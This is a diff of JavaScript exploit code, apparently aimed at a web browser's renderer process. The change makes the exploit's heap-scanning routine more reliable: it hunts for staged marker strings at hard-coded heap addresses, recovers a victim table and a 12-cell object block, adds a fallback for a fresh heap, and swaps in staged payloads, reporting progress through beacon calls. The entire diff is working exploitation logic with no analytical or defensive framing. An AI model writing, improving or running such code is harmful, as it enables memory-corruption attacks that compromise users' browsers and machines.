@@ -1596,12 +1596,30 @@ function run_preplaced_graph(idx, plan) {
           walk(0, 2040);
           return out;
         };
-        const findMarker = (v, v2) => {
+        const findMarker = (v, v2, hint) => {
           // Only scan chunks known to be mapped: the victim chunk itself and
           // the core heap chunks seen in every boot (0x1000000000 is unmapped).
           const vc = victim_table - (victim_table % CHUNK_SIZE);
           const list = [vc, 0x1001b00000, 0x1000100000, 0x1000200000, 0x1000300000, 0x1001c00000, 0x1001d00000, 0x1001900000, 0x1001800000, 0x1001e00000, 0x1001f00000];
           const seenC = {};
+          const scanPage = (pgb) => {
+            const hits = pageMarkers(pgb, v);
+            for (let hi = 0; hi < hits.length; hi++) {
+              if (exactAt(hits[hi] + 8, v2)) return hits[hi];
+              send_beacon_sync('FINDMISS', 'a=0x' + hex64(hits[hi]) + '|v2=0x' + hex64(v2));
+            }
+            return 0;
+          };
+          // Hints come from already validated markers (mapped memory), so the
+          // likely page can be tried before walking the whole chunk. A nearby
+          // neighbour is the common case; allocator page wraps fall back to a
+          // full chunk walk below.
+          let hintedPage = 0;
+          if (hint) {
+            hintedPage = hint - (hint % PAGE_SIZE);
+            const hit = scanPage(hintedPage);
+            if (hit) return hit;
+          }
           for (let li = 0; li < list.length; li++) {
             const cb3 = list[li];
             if (!cb3 || seenC[cb3]) continue;
@@ -1609,11 +1627,9 @@ function run_preplaced_graph(idx, plan) {
             send_beacon_sync('SCANCHUNK', 'cb=0x' + hex64(cb3) + '|v=0x' + hex64(v));
             for (let pg = 0; pg < CHUNK_SIZE / PAGE_SIZE; pg++) {
               const pgb = cb3 + pg * PAGE_SIZE;
-              const hits = pageMarkers(pgb, v);
-              for (let hi = 0; hi < hits.length; hi++) {
-                if (exactAt(hits[hi] + 8, v2)) return hits[hi];
-                send_beacon_sync('FINDMISS', 'a=0x' + hex64(hits[hi]) + '|v2=0x' + hex64(v2));
-              }
+              if (pgb === hintedPage) continue;
+              const hit = scanPage(pgb);
+              if (hit) return hit;
             }
           }
           return 0;
@@ -1665,7 +1681,7 @@ function run_preplaced_graph(idx, plan) {
           }
           beacon('STAGE_FIND', 'mi=' + mi + '|front=0x' + hex64(frontGuess) + '|heapScan=1');
           flush_beacons();
-          const addr = findMarker(m1, m2);
+          const addr = findMarker(m1, m2, frontGuess);
           send_beacon_sync('FRESHPROBE', 'mi=' + mi + '|addr=0x' + hex64(addr));
           if (addr) {
             const cell = addr - 20 - MARKER_OFFSET;
@@ -1784,49 +1800,86 @@ function run_preplaced_graph(idx, plan) {
         return ch;
       };
       if (found.length !== 1) {
-        let actualBases = null;
+        // Cold-start fallback: the staged strings are still alive, but the
+        // allocator can place the 12-cell block far outside the +/-128 index
+        // window (and outside the fitted grid) on a fresh renderer heap. In
+        // that case bestPlan is null, so locate every marker with the heap
+        // scanner instead of giving up. Markers are unique and validated as a
+        // pair, so a heap hit is as strict as a candidate hit.
+        let actualBases = bestPlan ? bestPlan.all_bases.slice() : new Array(12).fill(0);
         if (bestPlan) {
-          actualBases = bestPlan.all_bases.slice();
           for (let i = bestReached; i < 12; i++) actualBases[i] = 0;
           if (bestReached === bestFailMi && tailHits.length === 1) actualBases[bestFailMi] = tailHits[0];
-          // Fill any remaining missing index: try the next cell first, else a
-          // heap-wide marker scan for that index.
-          for (let i = 0; i < 12; i++) {
-            if (actualBases[i]) continue;
-            let base = 0;
-            if (i > 0 && actualBases[i - 1]) {
-              const cand = actualBases[i - 1] + 80;
-              if (baseHit(STAGE_MARKERS[i], STAGE_MARKERS_2[i], cand)) base = cand;
+        }
+        let heapRescued = 0;
+        for (let i = 0; i < 12; i++) {
+          if (actualBases[i]) continue;
+          let base = 0;
+          if (i > 0 && actualBases[i - 1]) {
+            const prev = actualBases[i - 1];
+            const cands = [prev + 80];
+            if (prev % PAGE_SIZE === 0x3f70) {
+              cands.push(page_base_of(prev) + PAGE_SIZE);
+            } else if (prev % PAGE_SIZE === 0x3fc0) {
+              cands.push(page_base_of(prev) + PAGE_SIZE);
             }
-            if (!base) {
-              const addr = findMarker(STAGE_MARKERS[i], STAGE_MARKERS_2[i]);
-              if (addr) base = addr - 20 - MARKER_OFFSET;
+            for (let ci = 0; ci < cands.length; ci++) {
+              if ((cands[ci] % CHUNK_SIZE) + 0x50 > CHUNK_SIZE) continue;
+              if (baseHit(STAGE_MARKERS[i], STAGE_MARKERS_2[i], cands[ci])) {
+                base = cands[ci];
+                break;
+              }
             }
-            if (base) actualBases[i] = base;
           }
+          if (!base) {
+            let hint = 0;
+            if (i > 0 && actualBases[i - 1]) {
+              const guess = actualBases[i - 1] + 80;
+              if (guess - (guess % CHUNK_SIZE) === actualBases[i - 1] - (actualBases[i - 1] % CHUNK_SIZE)) hint = guess;
+            }
+            const addr = findMarker(STAGE_MARKERS[i], STAGE_MARKERS_2[i], hint);
+            if (addr) {
+              base = addr - 20 - MARKER_OFFSET;
+              heapRescued++;
+            }
+          }
+          if (base) actualBases[i] = base;
+          else break;
         }
         let known = 0;
-        if (actualBases) for (let i = 0; i < 12; i++) if (actualBases[i]) known++;
+        for (let i = 0; i < 12; i++) if (actualBases[i]) known++;
+        if (known === 12 && !bestPlan) {
+          send_beacon_sync(
+            'STAGE_HEAP',
+            'best=none|rescued=' + heapRescued + '|b0=0x' + hex64(actualBases[0]) + '|b6=0x' + hex64(actualBases[6]) + '|b11=0x' + hex64(actualBases[11]),
+          );
+        }
         let rebuiltNodes = 0;
         let reusedChain = null;
-        if (bestPlan && known === 12) {
-          reusedChain = try_chain_reuse(bestPlan, actualBases);
-          if (reusedChain) adopt_chain(bestPlan, actualBases, reusedChain);
+        const targetPlan = bestPlan || plan;
+        if (known === 12) {
+          reusedChain = try_chain_reuse(targetPlan, actualBases);
+          if (reusedChain) adopt_chain(targetPlan, actualBases, reusedChain);
           else {
-            const hint = tailHits.length === 1 ? tailHits[0] + (tailNext ? 160 : 80) : actualBases[11] + 80;
-            rebuiltNodes = rebuild_nodes(bestPlan, actualBases, hint);
+            let hint = 0;
+            if (bestPlan) hint = tailHits.length === 1 ? tailHits[0] + (tailNext ? 160 : 80) : actualBases[11] + 80;
+            else {
+              const guess = actualBases[11] + 80;
+              if ((guess % CHUNK_SIZE) + 0x50 <= CHUNK_SIZE) hint = guess;
+            }
+            rebuiltNodes = rebuild_nodes(targetPlan, actualBases, hint);
           }
         }
         if (!rebuiltNodes && !reusedChain) {
           beacon(
             'STAGE_SCAN',
-            'best=' + bestAt + '|reached=' + bestReached + '|failMi=' + bestFailMi + '|mask=' + (mask || 'none') + '|found=' + (found.join(',') || 'none') + '|tried=' + tried + '|idx=' + idx + '|want=0x' + hex64(marker_want) + '|tail=' + (tailHits.length ? tailHits.map((x) => '0x' + hex64(x)).join(',') : 'none') + '|tailNext=' + tailNext + '|known=' + known,
+            'best=' + bestAt + '|reached=' + bestReached + '|failMi=' + bestFailMi + '|mask=' + (mask || 'none') + '|found=' + (found.join(',') || 'none') + '|tried=' + tried + '|idx=' + idx + '|want=0x' + hex64(marker_want) + '|tail=' + (tailHits.length ? tailHits.map((x) => '0x' + hex64(x)).join(',') : 'none') + '|tailNext=' + tailNext + '|known=' + known + '|heapRescued=' + heapRescued,
           );
           throw new Error(
             'STAGE_ADDRESS_VALIDATION|b=' + bestAt + ':' + bestReached + '|fmi=' + bestFailMi + '|mi=' + marker_fail + '|idx=' + idx + '|m=' + (found.join(',') || 'none'),
           );
         }
-        plan = bestPlan;
+        plan = targetPlan;
         packed_properties = plan.packed_properties;
         packed_source = plan.packed_source;
         if (!reusedChain) for (let li = 0; li < 6; li++) loc[li].payload = plan.payloads[li];
